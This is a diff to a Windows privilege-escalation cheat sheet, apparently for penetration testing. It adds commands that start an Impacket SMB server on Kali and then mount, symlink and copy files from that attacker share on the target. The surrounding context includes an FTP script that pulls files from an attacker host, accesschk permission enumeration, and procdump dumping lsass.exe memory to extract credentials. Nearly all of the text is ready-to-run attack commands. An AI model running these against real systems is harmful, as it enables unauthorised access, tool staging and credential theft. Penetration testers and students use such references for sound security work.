@@ -169,7 +169,8 @@ accesschk.exe /accepteula -qwsu "Authenticated Users" *
 accesschk.exe /accepteula -qwsu "Users" *
 ```
 
-## Services / Scheduled Tasks 
+## Services / Scheduled Tasks
+
 ```bash
 # List services
 tasklist /svc
@@ -252,6 +253,16 @@ echo bin>> ftp.txt
 echo GET FILENAME>> ftp.txt
 echo bye>> ftp.txt
 ftp -v -n -s:ftp.txt
+
+# Impacket SMB Server
+# Kali - set up the SMB server
+smbserver.py KALI `pwd`                         # SMB1
+smbserver.py KALI `pwd` -smb2support            # SMB2
+# Windows
+dir \\IP_ADDRESS\KALI                           # List files / check connection
+net use \\IP_ADDRESS\KALI                       # Mount the share
+mklink /d  C:\Path\To\Folder \\IP_ADDRESS\Kali  # Create symlink to share
+copy \\IP_ADDRESS\KALI\Filename .               # Copy file into current directory
 ```
 
 ## Other Random Tricks
@@ -291,8 +302,6 @@ dir Z:
 Z:\procdump -accepteula -ma lsass.exe lsassdmp
 ```
 
-# Notes
-
-Some tips on Windows Privilege Escalation:
+# Some tips on Windows Privilege Escalation
 
 * Try running commands on your own machine first to test syntax - it can be far easier than trying to debug remotely.
